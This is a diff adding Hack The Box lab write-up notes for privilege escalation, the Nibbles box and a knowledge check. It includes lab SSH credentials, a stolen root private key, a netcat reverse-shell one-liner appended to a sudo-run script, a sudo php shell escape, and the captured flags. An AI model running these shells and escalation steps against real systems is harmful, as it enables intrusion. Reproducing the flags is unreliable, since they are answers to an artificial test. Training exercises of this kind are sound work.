@@ -194,4 +194,188 @@ msf auxiliary(scanner/http/wp_simple_backup_file_read) > cat /root/.msf4/loot/20
 
 # Privilege Escalation
 
+```
+ssh user1@154.57.164.72 -p 31231
+pass: password1
 
+```
+user1@ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:~$ whoami
+user1
+user1@ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:~$ sudo -l
+Matching Defaults entries for user1 on ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User user1 may run the following commands on ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:
+    (user2 : user2) NOPASSWD: /bin/bash
+user1@ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:~$ sudo -u user2 /bin/bash
+user2@ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:/home/user1$ whoami
+user2
+user2@ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:/home/user1$ cd /home/user2/
+user2@ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:~$ ls
+flag.txt
+user2@ng-2596136-gettingstartedprivesc-46o7y-f477b88c4-6mll7:~$ cat flag.txt
+HTB{l473r4l_m0v3m3n7}
+
+<img width="2670" height="708" alt="image" src="https://github.com/user-attachments/assets/881833eb-41cd-43a5-8e26-ed5e5a893445" />
+
+```
+cat /root/.ssh/id_rsa
+
+```
+<img width="2416" height="1196" alt="image" src="https://github.com/user-attachments/assets/f2ef38b2-a16a-4bfe-827f-0482efc2a29d" />
+
+```
+nano id_rsa
+
+chmod 600 id_rsa
+
+ssh root@154.57.164.72 -p 31231 -i id_rsa
+
+```
+<img width="2212" height="292" alt="image" src="https://github.com/user-attachments/assets/9f703908-3884-4a0e-a8af-72e65c2bc617" />
+
+# Nibbles - Initial Foothold
+
+```
+(root㉿kali)-[~/Desktop/HTB/sts]
+└─# gobuster dir -u http://10.129.22.158/nibbleblog/ -w /usr/share/seclists/Discovery/Web-Content/common.txt
+===============================================================
+Gobuster v3.8
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.129.22.158/nibbleblog/
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/seclists/Discovery/Web-Content/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.8
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+/.htaccess            (Status: 403) [Size: 308]
+/.hta                 (Status: 403) [Size: 303]
+/.htpasswd            (Status: 403) [Size: 308]
+/README               (Status: 200) [Size: 4628]
+/admin                (Status: 301) [Size: 325] [--> http://10.129.22.158/nibbleblog/admin/]
+/admin.php            (Status: 200) [Size: 1401]
+/content              (Status: 301) [Size: 327] [--> http://10.129.22.158/nibbleblog/content/]
+/index.php            (Status: 200) [Size: 2987]
+/languages            (Status: 301) [Size: 329] [--> http://10.129.22.158/nibbleblog/languages/]
+/plugins              (Status: 301) [Size: 327] [--> http://10.129.22.158/nibbleblog/plugins/]
+/themes               (Status: 301) [Size: 326] [--> http://10.129.22.158/nibbleblog/themes/]
+Progress: 4750 / 4750 (100.00%)
+===============================================================
+Finished
+===============================================================
+
+```
+<img width="2252" height="612" alt="image" src="https://github.com/user-attachments/assets/b5c3551c-d85d-4cd0-b0d0-b88803766bed" />
+
+<img width="2434" height="1436" alt="image" src="https://github.com/user-attachments/assets/647e4f28-dd88-4570-ac00-3af6299d229a" />
+
+<img width="2268" height="850" alt="image" src="https://github.com/user-attachments/assets/6535b78e-c58b-4130-8d31-5e6dbfe49c9d" />
+
+<img width="2308" height="796" alt="image" src="https://github.com/user-attachments/assets/efd03275-64e5-4ab7-a456-795a95906860" />
+
+<img width="2234" height="1182" alt="image" src="https://github.com/user-attachments/assets/37097dfd-d9b7-4d32-825d-918f96e4cd5d" />
+
+<img width="2638" height="692" alt="image" src="https://github.com/user-attachments/assets/166ead9e-4452-4bf1-bf90-46a6d41e3293" />
+
+<img width="2638" height="692" alt="image" src="https://github.com/user-attachments/assets/ebe16b80-0aec-4845-9931-3453229e39ed" />
+
+
+<img width="2618" height="1332" alt="image" src="https://github.com/user-attachments/assets/6a52bd78-266d-46f7-ae81-dbdc74f22755" />
+
+
+<img width="2510" height="1386" alt="image" src="https://github.com/user-attachments/assets/4bedab8a-f26e-4be9-83ad-392c98a015a1" />
+
+```
+ls
+personal.zip
+user.txt
+unzip personal.zip
+Archive:  personal.zip
+   creating: personal/
+   creating: personal/stuff/
+  inflating: personal/stuff/monitor.sh  
+ls
+personal
+personal.zip
+user.txt
+cd personal
+ls
+stuff
+cd stuff
+ls
+monitor.sh
+cp monitor.sh monitor.sh.backup
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.17.73 8443 >/tmp/f' | tee -a monitor.sh
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.17.73 8443 >/tmp/f
+ls
+monitor.sh
+monitor.sh.backup
+sudo ./monitor.sh
+'unknown': I need something more specific.
+/home/nibbler/personal/stuff/monitor.sh: 26: /home/nibbler/personal/stuff/monitor.sh: [[: not found
+/home/nibbler/personal/stuff/monitor.sh: 36: /home/nibbler/personal/stuff/monitor.sh: [[: not found
+/home/nibbler/personal/stuff/monitor.sh: 43: /home/nibbler/personal/stuff/monitor.sh: [[: not found
+rm: cannot remove '/tmp/f': No such file or directory
+
+```
+<img width="2096" height="768" alt="image" src="https://github.com/user-attachments/assets/6d0215b3-ee9d-4b1b-8e31-af464187d07f" />
+
+# Knowledge Check
+
+```
+                                                                                                                             
+┌──(root㉿kali)-[~/Desktop/HTB/sts]
+└─# nmap -sV -Pn 10.129.114.117   
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-07-22 09:44 EDT
+Nmap scan report for 10.129.114.117
+Host is up (0.94s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.1 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 16.96 seconds
+
+```
+<img width="2732" height="1664" alt="image" src="https://github.com/user-attachments/assets/4b69e1a6-92d1-4f55-9c6f-1c2fb428b557" />
+
+
+<img width="2498" height="1450" alt="image" src="https://github.com/user-attachments/assets/f0dad0c9-2847-4d8a-932a-1598f4684b01" />
+
+<img width="2646" height="1448" alt="image" src="https://github.com/user-attachments/assets/d84bb5ff-b25b-4607-a8c3-b11c83d11f5b" />
+
+<img width="2532" height="1030" alt="image" src="https://github.com/user-attachments/assets/c348724c-08fd-4725-bea0-0835e578263f" />
+
+```
+cd /home
+ls
+mrb3n
+cd mrb3n
+ls
+user.txt
+cat user.txt
+7002d65b149b0a4d19132a66feed21d8
+
+CMD="/bin/sh"
+sudo php -r "system('$CMD');"       
+whoami
+root
+cd /root
+ls
+root.txt
+snap
+cat root.txt
+f1fba6e9f71efb2630e6e34da6387842
+
+```
+<img width="2474" height="790" alt="image" src="https://github.com/user-attachments/assets/0343b4fb-ab5a-4133-8371-1085bb8cd80b" />
+
+
+<img width="760" height="978" alt="image" src="https://github.com/user-attachments/assets/65728547-c561-4191-ac2b-fc71f743f0fa" />
